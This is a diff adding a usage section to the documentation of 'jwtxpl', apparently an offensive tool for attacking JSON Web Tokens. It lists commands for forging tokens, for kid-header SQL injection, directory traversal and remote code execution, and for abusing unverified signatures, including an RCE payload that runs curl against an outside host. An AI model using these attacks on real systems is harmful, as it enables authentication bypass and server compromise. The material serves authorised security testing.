@@ -1,0 +1,49 @@
+In this section we will see some cool features of the jwtxpl. Lot of this features are "key related".
+This means that the key will be retrieved or generated using such features, so if you pass two or
+more key related arguments, this will create a conflict, and the tool will return an error (alerting
+you of what is going on)
+
+### Specify a Password
+
+JWTs can be signed using a password, use the --specify-key option to specify one:
+
+  - jwtxpl \<token\> -a hs256 -p \<key\>:\<value\> --specify-key \<yourpassword\>
+
+### Get Key From SSL Certs
+
+Sometimes JWTs are signed using the server ssl conncection private key. With the --auto-try option,
+passing the server domain as argument, the tool will grab the ssl server cert and will extract the
+public key from it.
+
+  - jwtxpl \<token\> -a hs256 -p \<key\>:\<value\> --auto-try \<domain\>
+
+### Inject The kid Header
+
+Developers can use multiple key to sign different tokens. In order to manage those keys, they need a
+key identifier, that result in the use of the kid header. The kid header can be affected by 3 known
+vulnerabilities; SQLi, Directory Traversal and Remote Code Execution. Use the option --inject-kid,
+and pass as argument the type of attack you want to run (sqli, dirtrv or rce). Last, you don't need
+to pass a key, since exploiting SQLi or Directory Traversal will force the key to be used. For RCE
+you don't need that the server validates the token, since the code is execute before.
+
+  - jwtxpl \<token\> -a hs256 -p \<key\>:\<value\> --inject-kid sqli
+  - jwtxpl \<token\> -a hs256 -p \<key\>:\<value\> --inject-kid dirtrv
+  - jwtxpl \<token\> -a hs256 --inject-kid rce
+
+### Use Custom RCE Payload
+
+Default payload for RCE is a basic sleep, that it's enough to verify if the server has validated the
+token. If you need to run another payload to confirm the RCE, pass the system command you want to run
+to the option --exec-via-kid.
+
+  - jwtxpl \<token\> -a hs256 --exec-via-kid "curl mydomain.com:8080"
+
+N.B. This is an RCE and not an OS command injection, since executing system command can be done via a
+ruby method.
+
+### Signature Not Verified
+
+Sometimes developers just miss to verify the signature. You can exploit that with the --unverified
+option. This will result in the tool appending the original signature to you crafted token.
+
+  - jwtxpl \<token\> -a hs256 -p \<key\>:\<value\> --unverified
